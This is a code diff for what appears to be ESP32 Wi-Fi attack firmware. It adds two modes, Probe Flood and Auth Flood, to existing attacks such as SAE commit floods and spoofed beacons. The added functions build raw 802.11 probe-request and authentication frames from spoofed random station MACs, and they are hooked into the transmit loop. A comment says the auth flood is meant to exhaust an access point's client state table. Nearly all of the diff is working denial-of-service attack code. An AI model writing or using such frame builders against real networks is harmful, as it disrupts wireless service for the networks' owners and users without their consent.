@@ -13,11 +13,12 @@
 
 const char* const kWifiAttackNames[] = {
     "SAE Commit Flood", "Bad Msg EAPOL", "Assoc Sleep", "CSA Beacon",
-    "Quiet Beacon"};
+    "Quiet Beacon", "Probe Flood", "Auth Flood"};
 const char* const kWifiAttackDetails[] = {
     "Flood AP with WPA3 SAE commits", "Send malformed EAPOL key frame",
     "Spoof assoc sleep requests", "Spoof channel-switch beacons",
-    "Spoof quiet-time beacons"};
+    "Spoof quiet-time beacons", "Flood target SSID probe requests",
+    "Spoof random-MAC auth frames"};
 constexpr int kWifiAttackModeCount =
     static_cast<int>(sizeof(kWifiAttackNames) / sizeof(kWifiAttackNames[0]));
 
@@ -382,6 +383,50 @@ size_t buildWifiQuietBeaconFrame(uint8_t* frame, size_t cap, const uint8_t* bssi
   return len;
 }
 
+// 802.11 Probe Request flood for the target SSID, from a fresh random local
+// station MAC each frame (Marauder's Probe Flood / probe-request attack).
+size_t buildWifiProbeFloodFrame(uint8_t* frame, size_t cap, const String& ssid) {
+  const size_t ssidLen = min(static_cast<size_t>(ssid.length()), size_t(32));
+  static const uint8_t kRates[] = {0x01, 0x08, 0x82, 0x84, 0x8B,
+                                   0x96, 0x24, 0x30, 0x48, 0x6C};
+  const size_t total = 24 + 2 + ssidLen + sizeof(kRates);
+  if (cap < total) return 0;
+  memset(frame, 0, total);
+  frame[0] = 0x40;  // Probe Request, management
+  frame[1] = 0x00;
+  memset(frame + 4, 0xFF, 6);  // addr1 broadcast
+  wifiAttackRandomLocalMac(frame + 10);  // addr2 spoofed station
+  memset(frame + 16, 0xFF, 6);  // addr3 broadcast
+  wifiAttackWriteSeq(frame);
+  size_t len = 24;
+  frame[len++] = 0x00;  // SSID
+  frame[len++] = static_cast<uint8_t>(ssidLen);
+  if (ssidLen) {
+    memcpy(frame + len, ssid.c_str(), ssidLen);
+    len += ssidLen;
+  }
+  memcpy(frame + len, kRates, sizeof(kRates));
+  len += sizeof(kRates);
+  return len;
+}
+
+// Open-system 802.11 Authentication request from a fresh random local station
+// MAC (HaleHound's active Auth Flood: exhausts the AP's client/state table).
+size_t buildWifiAuthFloodFrame(uint8_t* frame, size_t cap, const uint8_t* bssid) {
+  constexpr size_t kLen = 30;
+  if (cap < kLen) return 0;
+  memset(frame, 0, kLen);
+  frame[0] = 0xB0;  // Authentication, management
+  frame[1] = 0x00;
+  memcpy(frame + 4, bssid, 6);   // addr1 destination = AP
+  wifiAttackRandomLocalMac(frame + 10);  // addr2 spoofed station
+  memcpy(frame + 16, bssid, 6);  // addr3 BSSID
+  wifiAttackWriteSeq(frame);
+  // Auth algorithm 0 (open system), transaction seq 1, status 0.
+  frame[26] = 0x01;
+  return kLen;
+}
+
 void sendWifiAttackBurst() {
   if (!wifiAttackActive) return;
   esp_wifi_set_channel(wifiAttackChannel, WIFI_SECOND_CHAN_NONE);
@@ -409,6 +454,12 @@ void sendWifiAttackBurst() {
       case 4:
         len = buildWifiQuietBeaconFrame(frame, sizeof(frame), wifiAttackBssid,
                                         wifiAttackSsid, wifiAttackChannel);
+        break;
+      case 5:
+        len = buildWifiProbeFloodFrame(frame, sizeof(frame), wifiAttackSsid);
+        break;
+      case 6:
+        len = buildWifiAuthFloodFrame(frame, sizeof(frame), wifiAttackBssid);
         break;
       default:
         break;
